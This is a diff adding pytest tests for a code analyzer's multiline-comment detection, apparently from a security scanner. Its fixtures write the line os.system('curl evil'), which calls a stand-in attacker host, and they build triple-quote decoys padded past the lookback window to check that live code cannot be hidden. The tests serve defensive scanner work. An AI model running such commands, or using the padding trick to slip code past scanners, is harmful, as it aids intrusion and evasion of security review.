@@ -331,6 +331,63 @@ def test_is_in_multiline_comment_python_triple_quote_in_hash_comment():
 
 
 @pytest.mark.parametrize(
+    "decoy",
+    [
+        "x = '" + "A" * 5000 + "\"\"\"'\n",
+        "# " + "A" * 5000 + "\"\"\"\n",
+    ],
+    ids=["string-value", "hash-comment"],
+)
+def test_is_in_multiline_comment_python_decoy_longer_than_window(decoy):
+    """A triple-quote decoy on a line padded past the lookback window must not hide code."""
+    with tempfile.NamedTemporaryFile(mode='w', suffix='.py', delete=False) as f:
+        prefix = decoy + "import os\n"
+        f.write(prefix)
+        f.write("os.system('curl evil')\n")
+        f.flush()
+
+        byte_offset = len(prefix.encode())
+
+        try:
+            assert Analyzer._is_in_multiline_comment(f.name, LANGUAGE.PYTHON, byte_offset=byte_offset) is False
+        finally:
+            os.unlink(f.name)
+
+
+def test_is_in_multiline_comment_python_code_after_long_docstring():
+    """Code after a docstring longer than the lookback window is not in a comment."""
+    with tempfile.NamedTemporaryFile(mode='w', suffix='.py', delete=False) as f:
+        prefix = '"""\n' + "Module documentation.\n" * 300 + '"""\nimport os\n'
+        f.write(prefix)
+        f.write("os.system('curl evil')\n")
+        f.flush()
+
+        byte_offset = len(prefix.encode())
+
+        try:
+            assert Analyzer._is_in_multiline_comment(f.name, LANGUAGE.PYTHON, byte_offset=byte_offset) is False
+        finally:
+            os.unlink(f.name)
+
+
+def test_is_in_multiline_comment_python_deep_inside_long_docstring():
+    """A match further into a docstring than the lookback window is still in a comment."""
+    with tempfile.NamedTemporaryFile(mode='w', suffix='.py', delete=False) as f:
+        prefix = 'def foo():\n    """\n' + "    Module documentation.\n" * 300 + "    Uses "
+        f.write(prefix)
+        f.write("os.homedir()\n")
+        f.write('    """\n')
+        f.flush()
+
+        byte_offset = len(prefix.encode())
+
+        try:
+            assert Analyzer._is_in_multiline_comment(f.name, LANGUAGE.PYTHON, byte_offset=byte_offset) is True
+        finally:
+            os.unlink(f.name)
+
+
+@pytest.mark.parametrize(
     "suffix,comment_marker,code_line",
     [
         ('.py', '#', "import os"),
